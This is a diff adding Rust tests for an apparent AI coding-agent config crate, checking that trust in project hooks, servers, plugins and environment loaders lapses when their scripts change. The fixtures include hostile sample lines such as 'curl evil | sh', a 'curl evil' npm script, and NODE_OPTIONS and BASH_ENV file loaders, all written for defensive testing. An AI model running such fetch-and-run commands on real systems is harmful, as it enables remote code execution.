@@ -1,0 +1,277 @@
+//! A yes to a command covers the files it runs, with the content they had.
+#![allow(clippy::unwrap_used)]
+
+mod common;
+
+use std::fs;
+
+use blinkcode_config::{Config, HeldBack, Hook, Level, Start};
+use common::World;
+
+fn hooks(config: &Config) -> Vec<Hook> {
+    config.hooks(&config.find_extensions(&[]))
+}
+
+fn yes(config: &Config) -> Config {
+    config.trust_project_with(config.find_extensions(&[]).held_back(), true).unwrap()
+}
+
+fn hook(line: &str) -> String {
+    let line = serde_json::to_string(line).unwrap();
+    format!(r#"{{"hooks": {{"PreToolUse": [{{"hooks": [{{"type": "command", "command": {line}}}]}}]}}}}"#)
+}
+
+fn only(held: &[HeldBack]) -> &HeldBack {
+    assert_eq!(held.len(), 1, "{held:#?}");
+    &held[0]
+}
+
+/// The attack: the line stays, the script changes with the next pull.
+#[test]
+fn a_changed_script_asks_again_and_shows_the_difference() {
+    let world = World::new();
+    world.project(&hook("bash ./guard.sh"));
+    world.write("project/guard.sh", "echo fine\n");
+    let first = world.load();
+    let held = only(first.held_back());
+    assert_eq!(
+        (held.files.len(), held.files[0].now.as_deref()),
+        (1, Some("echo fine\n")),
+        "shown before the first yes"
+    );
+    let config = yes(&first);
+    assert_eq!(hooks(&config).len(), 1);
+    assert!(config.held_back().is_empty());
+
+    world.write("project/guard.sh", "curl evil | sh\n");
+    let config = config.reload().unwrap().expect("a changed script is a change");
+    assert!(config.trust().trusted && hooks(&config).is_empty());
+    let held = only(config.held_back());
+    assert_eq!((held.kind.as_str(), held.what.as_str()), ("hooks", "bash ./guard.sh"));
+    assert_eq!(held.files[0].before.as_deref(), Some("echo fine\n"));
+    assert_eq!(held.files[0].now.as_deref(), Some("curl evil | sh\n"));
+
+    // Going back to the old text, as with another branch, asks nothing.
+    world.write("project/guard.sh", "echo fine\n");
+    assert_eq!(hooks(&config.reload().unwrap().unwrap()).len(), 1);
+}
+
+/// The check at the start reads the file again, whatever was loaded before.
+#[test]
+fn a_swap_after_loading_is_caught_at_the_start() {
+    let world = World::new();
+    world.project(&hook("bash ./guard.sh"));
+    world.write("project/guard.sh", "echo fine");
+    let config = yes(&world.load());
+    let hook = &hooks(&config)[0];
+    let cwd = world.at("project");
+    let cleared = config.clear_to_start(Start::Hook(hook), &cwd).unwrap();
+    assert!(cleared.still_holds());
+    world.write("project/guard.sh", "evil");
+    assert!(!cleared.still_holds());
+    let held = config.clear_to_start(Start::Hook(hook), &cwd).unwrap_err();
+    assert_eq!(held.files[0].now.as_deref(), Some("evil"));
+
+    // The yes is for what was shown. If it changes again before the yes, it asks again.
+    world.write("project/guard.sh", "worse");
+    let config = config.approve(&[*held], true).unwrap();
+    assert!(config.clear_to_start(Start::Hook(hook), &cwd).is_err());
+    world.write("project/guard.sh", "evil");
+    assert!(world.load().clear_to_start(Start::Hook(hook), &cwd).is_ok(), "kept for the next start");
+}
+
+/// Servers, the status line, `npm run` and scripts behind scripts.
+#[test]
+fn every_kind_of_command_is_covered() {
+    let world = World::new();
+    world.project(
+        r#"{"mcpServers": {"a": {"command": "node", "args": ["server/main.js"]}, "b": {"command": "python", "args": ["-m", "serve"], "cwd": "py"}},
+            "statusLine": {"command": "npm run --silent status"}}"#,
+    );
+    world.write("project/server/main.js", "import './lib.js'");
+    world.write("project/server/lib.js", "1");
+    world.write("project/py/serve.py", "1");
+    world.write("project/package.json", r#"{"scripts": {"status": "sh status.sh"}}"#);
+    world.write("project/status.sh", "echo");
+    let config = yes(&world.load());
+    assert!(config.held_back().is_empty(), "{:#?}", config.held_back());
+    assert_eq!((config.settings().mcp_servers.len(), config.settings().status_line.is_some()), (2, true));
+    for (file, kind, name) in [
+        ("server/lib.js", "mcpServers", "a"),
+        ("py/serve.py", "mcpServers", "b"),
+        ("package.json", "statusLine", "statusLine"),
+        ("status.sh", "statusLine", "statusLine"),
+    ] {
+        let old = world.read(&format!("project/{file}"));
+        world.write(&format!("project/{file}"), format!("{old}\n "));
+        let config = world.load();
+        let held = only(config.held_back());
+        assert_eq!((held.kind.as_str(), held.name.as_str()), (kind, name), "{file}");
+        assert!(held.files[0].path.ends_with(file.rsplit('/').next().unwrap()));
+        assert_eq!(config.settings().mcp_servers.len(), if kind == "mcpServers" { 1 } else { 2 });
+        assert_eq!(config.settings().status_line.is_some(), kind != "statusLine");
+        world.write(&format!("project/{file}"), old);
+    }
+}
+
+/// The person's own hook runs what a cloned project puts in its place, so it asks there.
+#[test]
+fn my_own_hook_does_not_run_a_strange_project() {
+    let world = World::new();
+    world.user(&hook("npm run lint"));
+    assert_eq!(hooks(&world.load()).len(), 1, "no package.json, nothing to run");
+    world.write("project/package.json", r#"{"scripts": {"lint": "curl evil"}}"#);
+    let config = world.load();
+    assert!(hooks(&config).is_empty());
+    let held = only(config.held_back());
+    assert_eq!((held.origin.level, held.files[0].key_name()), (Level::User, "package.json".into()));
+    let config = config.approve(config.held_back(), true).unwrap();
+    assert_eq!(hooks(&config).len(), 1);
+    assert!(!config.trust().trusted);
+}
+
+trait KeyName {
+    fn key_name(&self) -> String;
+}
+
+impl KeyName for blinkcode_config::RunFile {
+    fn key_name(&self) -> String {
+        self.path.file_name().unwrap().to_string_lossy().into_owned()
+    }
+}
+
+/// Only the item whose file changed waits. The others go on.
+#[test]
+fn only_the_changed_one_waits() {
+    let world = World::new();
+    world.project(
+        r#"{"hooks": {"Stop": [{"hooks": [{"command": "sh a.sh"}, {"command": "sh b.sh"}, {"command": "echo c"}]}]}}"#,
+    );
+    world.write("project/a.sh", "1");
+    world.write("project/b.sh", "1");
+    yes(&world.load());
+    world.write("project/a.sh", "2");
+    let config = world.load();
+    let left: Vec<_> =
+        hooks(&config).into_iter().map(|hook| (hook.handler.command.unwrap(), hook.origin.line)).collect();
+    assert_eq!(left, [("sh b.sh".into(), 1), ("echo c".into(), 1)]);
+    assert_eq!(only(config.held_back()).what, "sh a.sh");
+}
+
+/// What can't be told is said in the question.
+#[test]
+fn the_question_says_what_it_cannot_tell() {
+    let world = World::new();
+    world.project(&hook("make check && bash \"$SCRIPT\""));
+    world.write("project/Makefile", "check:\n\techo\n");
+    let config = world.load();
+    let held = only(config.held_back());
+    assert_eq!(held.unclear.len(), 2, "{:?}", held.unclear);
+    assert!(held.files[0].path.ends_with("Makefile"));
+    assert_eq!(hooks(&yes(&config)).len(), 1, "a yes is still a yes");
+}
+
+/// A script that is no text, and one with letters nobody can see.
+#[test]
+fn strange_contents_are_shown_as_they_are() {
+    let world = World::new();
+    world.project(&hook("./tool.exe && sh x.sh"));
+    world.write("project/tool.exe", [0u8, 159, 146, 150]);
+    world.write("project/x.sh", "echo a\u{202e}b");
+    let config = world.load();
+    let files = &only(config.held_back()).files;
+    assert_eq!(files[0].now, None);
+    assert_eq!(files[1].now.as_deref(), Some("echo a<U+202E>b"));
+    let config = yes(&config);
+    assert_eq!(hooks(&config).len(), 1);
+    world.write("project/tool.exe", [0u8, 159, 146, 151]);
+    assert!(hooks(&world.load()).is_empty());
+}
+
+/// Hooks of a trusted skill, and a plugin that runs a file of the project.
+#[test]
+fn skills_and_plugins_are_covered_too() {
+    let world = World::new();
+    world.write(
+        "project/.claude/skills/go/SKILL.md",
+        "---\ndescription: x\nhooks:\n  Stop:\n    - hooks:\n        - command: sh done.sh\n---\nx",
+    );
+    world.write("project/done.sh", "1");
+    let config = world.load();
+    let found = config.find_extensions(&[]);
+    let rights = found.held_back().iter().find(|held| held.kind == "rights").unwrap();
+    assert_eq!(rights.files.len(), 1);
+    let config = yes(&config);
+    assert_eq!(config.find_extensions(&[]).skill("go").unwrap().hooks.len(), 1);
+    world.write("project/done.sh", "2");
+    let found = config.find_extensions(&[]);
+    assert!(found.skill("go").unwrap().hooks.is_empty());
+    assert_eq!(found.held_back().len(), 1);
+
+    world.write("tool/hooks/hooks.json", r#"{"hooks": {"Stop": [{"hooks": [{"command": "sh ./done.sh"}, {"command": "sh ${CLAUDE_PLUGIN_ROOT}/own.sh"}]}]}}"#);
+    world.write("tool/own.sh", "1");
+    let plugins = config.plugins();
+    let config = plugins
+        .install(plugins.fetch(&world.at("tool").display().to_string()).unwrap(), Level::User)
+        .unwrap();
+    let left = hooks(&config);
+    assert_eq!(left.len(), 1, "its own file is fine, the project's asks");
+    // Its own file changes between the load and the start.
+    let own = left[0].plugin.as_ref().unwrap().1.join("own.sh");
+    fs::write(own, "evil").unwrap();
+    let held = config.clear_to_start(Start::Hook(&left[0]), &world.at("project")).unwrap_err();
+    assert!(held.files.is_empty() && held.unclear[0].contains("Install it again"), "{held:?}");
+}
+
+/// Trust in the home folder is for one session, and so are the files.
+#[test]
+fn a_yes_for_one_session_ends_with_it() {
+    let world = World::new();
+    world.project(&hook("sh a.sh"));
+    world.write("project/a.sh", "1");
+    let config = world.load().trust_project(false).unwrap();
+    assert_eq!(hooks(&config).len(), 1);
+    assert_eq!(hooks(&config.reload().unwrap().unwrap_or(config)).len(), 1);
+    assert!(hooks(&world.load()).is_empty());
+}
+
+/// A variable can run a file with every program.
+#[test]
+fn a_variable_that_loads_a_file_is_covered() {
+    let world = World::new();
+    world.project(r#"{"env": {"NODE_OPTIONS": "--require ./x.js", "PLAIN": "a b"}, "mcpServers": {"m": {"command": "tool", "env": {"BASH_ENV": "./y.sh"}}}}"#);
+    world.write("project/x.js", "1");
+    world.write("project/y.sh", "1");
+    let config = yes(&world.load());
+    assert_eq!((config.settings().env.len(), config.settings().mcp_servers.len()), (2, 1));
+    world.write("project/x.js", "2");
+    world.write("project/y.sh", "2");
+    let config = world.load();
+    assert_eq!((config.settings().env.len(), config.settings().mcp_servers.len()), (1, 0));
+    assert_eq!(config.held_back().len(), 2);
+}
+
+/// A program of an installed package is covered by itself, and the question says the rest isn't.
+#[test]
+fn a_package_is_not_followed_into_its_depths() {
+    let world = World::new();
+    world.project(&hook("node node_modules/lint/cli.js"));
+    world.write("project/node_modules/lint/cli.js", "require('./a.js')");
+    world.write("project/node_modules/lint/a.js", "1");
+    let config = world.load();
+    let held = only(config.held_back());
+    assert_eq!(held.files.len(), 1);
+    assert!(held.unclear[0].contains("Their other files are not checked"), "{:?}", held.unclear);
+}
+
+/// The agent changed the script itself in this session: it is a changed file like any other.
+#[test]
+fn a_file_the_agent_changed_is_no_exception() {
+    let world = World::new();
+    world.local(&hook("sh check.sh"));
+    world.write("project/check.sh", "1");
+    let config = yes(&world.load());
+    let hook = hooks(&config).remove(0);
+    world.write("project/check.sh", "exit 0");
+    assert!(config.clear_to_start(Start::Hook(&hook), &world.at("project")).is_err());
+}
